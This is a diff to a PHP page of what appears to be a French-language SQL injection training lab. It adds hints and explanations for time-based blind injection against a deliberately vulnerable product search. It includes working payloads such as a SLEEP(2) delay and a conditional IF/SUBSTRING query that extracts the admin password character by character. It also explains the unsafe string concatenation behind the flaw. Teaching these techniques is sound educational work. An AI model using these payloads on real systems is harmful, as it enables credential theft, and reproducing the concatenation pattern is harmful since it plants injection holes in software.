@@ -22,9 +22,29 @@ Layout::renderHeader("Activité 08 — Blind Temporelle", "Mesure du temps d'ex�
 ?>
 <section class="card vuln-card">
         <h2>Recherche — Version vulnérable</h2>
+        <?php
+        $hintPayloads = json_encode([
+            ['label' => 'Déclencher une pause de ~2 secondes avec SLEEP(2)', 'value' => "Clavier' AND SLEEP(2) -- -"],
+            ['label' => "Pause de ~2s seulement si le 1er caractère du mot de passe admin est 'a'", 'value' => "Clavier' AND IF(SUBSTRING((SELECT password FROM users WHERE username='admin'), 1, 1) = 'a', SLEEP(2), 0) -- -"],
+        ], JSON_UNESCAPED_UNICODE);
+        $explainItems = json_encode([
+            [
+                'title' => '1) Confirmer l’injection par délai fixe',
+                'code' => "Clavier' AND SLEEP(2) -- -",
+                'detail' => "• Requête générée : SELECT id FROM products WHERE name = 'Clavier' AND SLEEP(2) -- -'\n• MySQL évalue d'abord name = 'Clavier' : comme une ligne correspond, il exécute la partie droite SLEEP(2), mettant la requête en pause 2 secondes.\n• Si le produit n'existait pas, SLEEP(2) ne serait jamais appelé."
+            ],
+            [
+                'title' => '2) Exfiltration conditionnelle basée sur le temps',
+                'code' => "Clavier' AND IF(SUBSTRING((SELECT password FROM users WHERE username='admin'), 1, 1) = 'a', SLEEP(2), 0) -- -",
+                'detail' => "• IF(condition, valeur_si_vrai, valeur_si_faux) exécute SLEEP(2) uniquement si la condition est vraie, et retourne immédiatement 0 sinon.\n• En mesurant le temps de réponse (~2.000 s vs ~0.001 s), l'attaquant déduit si le 1er caractère du mot de passe d'admin est 'a', même si la page affiche toujours le même texte."
+            ],
+        ], JSON_UNESCAPED_UNICODE);
+        ?>
         <button class="hint-button" type="button"
                 data-hint-title="Indice — Blind Temporelle"
-                data-hint="Injectez un délai conditionnel MySQL avec SLEEP(2) : Clavier' AND SLEEP(2) --  et observez le temps de réponse (~2.000 secondes).">
+                data-hint-target="#name"
+                data-hint="Injectez un délai MySQL avec SLEEP(2) : Clavier' AND SLEEP(2) -- - et observez le temps de réponse (~2.000 secondes)."
+                data-hint-payloads="<?= htmlspecialchars($hintPayloads, ENT_QUOTES, 'UTF-8') ?>">
             Indice
         </button>
         <form method="GET">
@@ -45,8 +65,14 @@ Layout::renderHeader("Activité 08 — Blind Temporelle", "Mesure du temps d'ex�
         <?php if ($error !== ''): ?>
             <div class="message error"><?= htmlspecialchars($error) ?></div>
         <?php endif; ?>
-        <div class="message">
-            <strong>Pourquoi c'est vulnérable :</strong> L'exécution de fonctions SQL temporelles (<code>SLEEP()</code>, <code>BENCHMARK()</code>) crée un canal auxiliaire mesurable même lorsque la réponse HTTP est totalement identique.
+        <div class="explain-actions">
+            <button class="explain-button" type="button"
+                    data-explain-title="Explication — Blind SQLi Temporelle"
+                    data-explain-heading="Analyse de la faille et des payloads"
+                    data-explain-summary="Pourquoi c'est vulnérable :&#10;Même si la réponse HTTP est totalement identique (aucune donnée ni différence booléenne visible), la concaténation de $name dans WHERE name = '$name' permet d'exécuter des fonctions SQL coûteuses en temps comme SLEEP() ou BENCHMARK(). Le chronomètre devient un canal auxiliaire d'exfiltration."
+                    data-explain-items="<?= htmlspecialchars($explainItems, ENT_QUOTES, 'UTF-8') ?>">
+                Explication
+            </button>
         </div>
         <?php Layout::renderFooter(true); ?>
 
